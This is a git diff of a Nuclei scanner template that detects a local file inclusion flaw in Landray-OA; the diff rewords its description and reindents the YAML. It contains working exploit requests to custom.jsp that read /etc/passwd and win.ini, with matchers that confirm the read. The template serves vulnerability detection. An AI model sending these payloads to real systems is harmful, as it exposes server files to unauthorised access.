@@ -4,10 +4,10 @@ info:
   name: Landray-OA - Local File Inclusion
   author: pikpikcu,daffainfo
   severity: high
-  description: Landray-OA is susceptible to local file inclusion.
+  description: The Landray-OA system can be tricked into showing internal server files. This 'Local File Inclusion' issue could expose sensitive data, increasing risk of unauthorized access. The IT team should investigate and apply necessary security updates.
   reference:
-    - https://www.aisoutu.com/a/1432457
-    - https://mp.weixin.qq.com/s/TkUZXKgfEOVqoHKBr3kNdw
+  - https://www.aisoutu.com/a/1432457
+  - https://mp.weixin.qq.com/s/TkUZXKgfEOVqoHKBr3kNdw
   classification:
     cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:N/A:N
     cvss-score: 8.6
@@ -21,33 +21,33 @@ info:
   tags: cnvd,cnvd2021,landray,lfi,vuln
 
 http:
-  - raw:
-      - |
-        POST /sys/ui/extend/varkind/custom.jsp HTTP/1.1
-        Host: {{Hostname}}
-        Accept: */*
-        Content-Type: application/x-www-form-urlencoded
+- raw:
+  - |
+    POST /sys/ui/extend/varkind/custom.jsp HTTP/1.1
+    Host: {{Hostname}}
+    Accept: */*
+    Content-Type: application/x-www-form-urlencoded
 
-        var={"body":{"file":"file:///etc/passwd"}}
-      - |
-        POST /sys/ui/extend/varkind/custom.jsp HTTP/1.1
-        Host: {{Hostname}}
-        Accept: */*
-        Content-Type: application/x-www-form-urlencoded
+    var={"body":{"file":"file:///etc/passwd"}}
+  - |
+    POST /sys/ui/extend/varkind/custom.jsp HTTP/1.1
+    Host: {{Hostname}}
+    Accept: */*
+    Content-Type: application/x-www-form-urlencoded
 
-        var={"body":{"file":"file:///c://windows/win.ini"}}
+    var={"body":{"file":"file:///c://windows/win.ini"}}
 
-    stop-at-first-match: true
+  stop-at-first-match: true
 
-    matchers-condition: and
-    matchers:
-      - type: regex
-        regex:
-          - "root:.*:0:0:"
-          - "for 16-bit app support"
-        condition: or
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - "root:.*:0:0:"
+    - "for 16-bit app support"
+    condition: or
 
-      - type: status
-        status:
-          - 200
+  - type: status
+    status:
+    - 200
 # digest: 4a0a00473045022024354606580c947eb0521e8deed74a760d4a089d903d94ac68609f2a46d066d2022100f4cd4b9cebe915fb0e208739729fb9e8e7fdd72a4e498f302430acf49224c95a:922c64590222798bb761d5b6d8e72950
